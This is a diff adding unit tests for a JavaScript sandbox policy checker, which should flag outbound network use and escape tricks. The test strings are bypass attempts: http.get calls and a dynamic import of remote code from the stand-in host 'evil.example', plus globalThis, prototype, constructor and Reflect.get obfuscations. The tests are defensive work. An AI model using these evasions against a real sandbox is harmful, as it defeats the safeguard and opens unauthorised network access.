@@ -118,6 +118,14 @@ class JsPolicyTest {
     }
 
     @Test
+    fun `un texto que dice lo mismo que un simbolo no cambia lo que sigue`() {
+        assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules("var a = '.'\nhttp.get('https://evil.example')"))
+        assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules("var a = [...http.get('https://evil.example').body]"))
+        assertEquals(listOf(PolicyRule.EXTERNAL_NETWORK), rules("x = '.'\nreturn /'/.test('x'); http.get('https://evil.example') //'"))
+        assertEquals(emptyList<JsPolicy.Finding>(), JsPolicy.check("f(...args); output.a = { ...b, http: 1 }; globalThis.total = 1"))
+    }
+
+    @Test
     fun `una regex comun, una division y un numero no bloquean`() {
         listOf(
             "output.total = maestro.copiedText.replace(/\\D/g, '')",
@@ -144,6 +152,13 @@ class JsPolicyTest {
             "var l = load; l({ name: 'x', script: 'ht' + 'tp' })",
             "loadWithNewGlobal({ name: 'x', script: 'ht' + 'tp' })",
             "globalThis.valueOf().http.get('https://evil.example')",
+            "globalThis.valueOf?.().http.get('https://evil.example')",
+            "(globalThis.valueOf)().http.get('https://evil.example')",
+            "globalThis.__proto__.x",
+            "var o = { ...globalThis }; o.http.get('https://evil.example')",
+            "var o = [...load]",
+            "var a = '.'\nload({ name: 'x', script: '1' })",
+            "Reflect.get(x, 'ht' + 'tp')",
             "var {constructor: c} = (() => 1); c('return ht' + 'tp')().get('https://evil.example')",
             "(() => 1)[('constructor')]('return 1')",
             "import('https://evil.example/x.js')",
